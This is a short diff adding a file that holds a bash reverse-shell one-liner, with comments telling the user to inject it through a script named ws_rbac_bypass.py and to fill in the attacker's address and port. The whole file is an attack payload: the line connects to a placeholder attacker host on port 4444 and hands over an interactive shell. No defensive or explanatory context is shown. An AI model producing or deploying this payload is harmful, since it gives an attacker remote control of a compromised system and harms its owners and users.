@@ -1,0 +1,4 @@
+# Inject via ws_rbac_bypass.py as the command argument
+# Replace ATTACKER_IP and PORT
+
+bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
